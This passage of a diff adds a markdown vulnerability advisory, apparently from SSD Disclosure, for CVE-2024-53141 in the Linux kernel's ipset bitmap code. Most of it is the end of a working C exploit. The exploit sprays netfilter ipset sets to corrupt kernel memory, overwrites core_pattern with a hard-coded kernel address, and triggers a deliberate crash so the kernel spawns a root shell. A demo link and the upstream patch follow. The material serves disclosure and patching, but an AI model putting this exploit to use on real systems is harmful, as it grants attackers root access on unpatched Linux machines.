+    dup2(stderrfd, 2);
+
+    char * shell[] = {
+      "/bin/sh",
+      NULL,
+    };
+    execve(shell[0], shell, NULL);
+    return 0;
+  }
+
+  int pds[2];
+  SYSCHK(pipe(pds));
+  int pid = fork();
+
+  if (pid == 0) {
+    char * ptr = NULL;
+    u8 b;
+    read(pds[0], & b, 1);
+    ptr[1] = 1;
+  }
+
+  SYSCHK(unshare(CLONE_NEWUSER | CLONE_NEWNET));
+  netlink_open(NETLINK_NETFILTER);
+  netlink_bind_msg(buffer);
+
+  pin_to_cpu(1);
+
+  char name[32];
+  memset(name, 0, sizeof(name));
+
+  u8 cidr = 16;
+  u32 end_ip = 13;
+
+  printf("[+] Fill the page memory\n");
+
+  for (int i = 0; i < 0x80; ++i) {
+    snprintf(name, sizeof(name), "before_%d", i);
+    create_bitmap_set(name, 0, end_ip);
+    netlink_next_msg();
+  }
+
+  printf("[+] Remove the last one then reclaim by evil set\n");
+  del_bitmap_set(name);
+  netlink_next_msg();
+  netlink_commit();
+
+  synchronize_rcu();
+  create_bitmap_set("evil", 0xFFFFFFFF - end_ip, 0xFFFFFFFF);
+  netlink_next_msg();
+
+  for (int i = 0; i < 0x80; ++i) {
+    snprintf(name, sizeof(name), "after_%d", i);
+    create_bitmap_set(name, 0, end_ip);
+    netlink_next_msg();
+  }
+  netlink_commit();
+
+  printf("[+] Add some more elements\n");
+  for (int i = 0; i < 0x80 - 1; ++i) {
+    snprintf(name, sizeof(name), "before_%d", i);
+    add_ip_range_to_set(name, 0, end_ip, 0, NULL);
+    netlink_next_msg();
+  }
+  for (int i = 0; i < 0x80; ++i) {
+    snprintf(name, sizeof(name), "after_%d", i);
+    add_ip_range_to_set(name, 0, end_ip, 0, NULL);
+    netlink_next_msg();
+  }
+  netlink_commit();
+
+  printf("[+] Craft evil object\n");
+  u32 first_ip = 0;
+  u32 last_ip = 0x100;
+  uint64_t near_core_pattern_addr = 0xffffffff82d74620;
+  struct extension ext = {
+    .bytes = 8,
+    .packets = __builtin_bswap64(near_core_pattern_addr),
+    .skbmark = ((u64) last_ip << 32) | (u64) first_ip,
+    .skbprio = 1,
+    .skbqueue = 0x0100
+  };
+
+  add_ip_range_to_set("evil", 0xFFFFFFFF - end_ip, 0, cidr, & ext);
+  netlink_add_flags(NLM_F_EXCL);
+  netlink_next_msg();
+  netlink_commit();
+
+  memset( & ext, 0, sizeof(ext));
+  ext.bytes = ~0;
+  ext.packets = ~0;
+
+  printf("[+] Overwrite core_pattern\n");
+  const char core_pattern[] = "|/proc/%P/exe";
+  struct extension tmp = {
+    .skbprio = 1
+  };
+
+  int offset = 0xf0;
+  for (int i = 0; i < strlen(core_pattern); ++i) {
+    netlink_clear_msg();
+    for (int j = 0; j < 8; ++j) {
+      u32 value = (i + offset) * 8 + j;
+      if ((core_pattern[i] >> j) & 1)
+        add_ip_range_to_set("after_0", value, 0, 0, & ext);
+      else
+        del_bitmap_element("after_0", value, & tmp);
+      netlink_next_msg();
+    }
+    netlink_commit();
+  }
+
+  char tmp_buf[100];
+  int core = SYSCHK(open("/proc/sys/kernel/core_pattern", O_RDONLY));
+  read(core, tmp_buf, sizeof(tmp_buf));
+  close(core);
+
+  if (strncmp((char * ) tmp_buf, core_pattern, strlen(core_pattern)) == 0) {
+    write(pds[1], "", 1);
+  } else {
+    printf("core pattern override failed?: %s\n", (char * ) tmp_buf);
+  }
+  while (1) {}
+  return 0;
+}
+```
+
+##### Demo
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/08/CVE_2024_53141.gif)
+
+##### Patch
+
+The patch is simple, by moving all checks to the `last_ip`
+
+```
+diff --git a/net/netfilter/ipset/ip_set_bitmap_ip.c b/net/netfilter/ipset/ip_set_bitmap_ip.c
+index e4fa00abde6a2a..5988b9bb9029dc 100644
+--- a/net/netfilter/ipset/ip_set_bitmap_ip.c
++++ b/net/netfilter/ipset/ip_set_bitmap_ip.c
+@@ -163,11 +163,8 @@ bitmap_ip_uadt(struct ip_set *set, struct nlattr *tb[],
+         ret = ip_set_get_hostipaddr4(tb[IPSET_ATTR_IP_TO], &ip_to);
+         if (ret)
+             return ret;
+-        if (ip > ip_to) {
++        if (ip > ip_to)
+             swap(ip, ip_to);
+-            if (ip < map->first_ip)
+-                return -IPSET_ERR_BITMAP_RANGE;
+-        }
+     } else if (tb[IPSET_ATTR_CIDR]) {
+         u8 cidr = nla_get_u8(tb[IPSET_ATTR_CIDR]);
+
+@@ -178,7 +175,7 @@ bitmap_ip_uadt(struct ip_set *set, struct nlattr *tb[],
+         ip_to = ip;
+     }
+
+-    if (ip_to > map->last_ip)
++    if (ip < map->first_ip || ip_to > map->last_ip)
+         return -IPSET_ERR_BITMAP_RANGE;
+
+     for (; !before(ip_to, ip); ip += map->hosts) {
+```
